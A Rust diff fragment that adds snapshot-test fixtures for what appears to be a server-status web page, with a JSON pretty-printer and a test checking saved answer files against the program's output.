+        ("silent-from-start", answer(few().list(&silent(None)))),
+        ("clean", answer(clean.list(&normal))),
+        (
+            "never",
+            answer(Record::new(&["app-01", "db-01", "web-01"]).list(&normal)),
+        ),
+        ("none", answer(Record::new(&[]).list(&normal))),
+        ("older", answer(older.list_of(&normal, false, NOW))),
+        ("hostile", hostile),
+        ("broken", hidden(&broken())),
+        ("reading", hidden(&Trouble::Reading)),
+    ])
+}
+
+/// One line for each key and for each server, so that a change of a file can be read.
+fn text(answer: &Value) -> String {
+    let mut lines = Vec::new();
+    for (key, value) in answer.as_object().unwrap() {
+        let value = match value
+            .as_array()
+            .filter(|rows| key == "servers" && !rows.is_empty())
+        {
+            None => value.to_string(),
+            Some(rows) => {
+                let rows: Vec<String> = rows.iter().map(|row| format!("    {row}")).collect();
+                format!("[\n{}\n  ]", rows.join(",\n"))
+            }
+        };
+        lines.push(format!("  {}: {value}", json!(key)));
+    }
+    format!("{{\n{}\n}}\n", lines.join(",\n"))
+}
+
+/// The tests of the page use another form than the program gives. To write the files again:
+/// `WRITE_ANSWERS=1 cargo test --locked -p web --lib the_saved_answers`.
+#[test]
+fn the_saved_answers_are_what_the_program_answers() {
+    let folder = Path::new(env!("CARGO_MANIFEST_DIR")).join("../../web/test/answers");
+    let answers = answers();
+    if std::env::var_os("WRITE_ANSWERS").is_some() {
+        fs::create_dir_all(&folder).unwrap();
+        for (name, answer) in &answers {
+            fs::write(folder.join(format!("{name}.json")), text(answer)).unwrap();
+        }
+    }
+    let mut files: Vec<String> = fs::read_dir(&folder)
+        .unwrap()
+        .map(|entry| entry.unwrap().file_name().into_string().unwrap())
+        .collect();
+    files.sort();
+    let mut names: Vec<String> = answers.keys().map(|name| format!("{name}.json")).collect();
+    names.sort();
+    assert_eq!(files, names);
+    for (name, answer) in &answers {
+        let saved = fs::read_to_string(folder.join(format!("{name}.json"))).unwrap();
+        assert!(
+            saved == text(answer),
+            "{name}.json is not what the program answers"
+        );
+    }
+    assert_eq!(parse_utc("2026-12-24T09:41:00Z").unwrap(), NOW);
+}
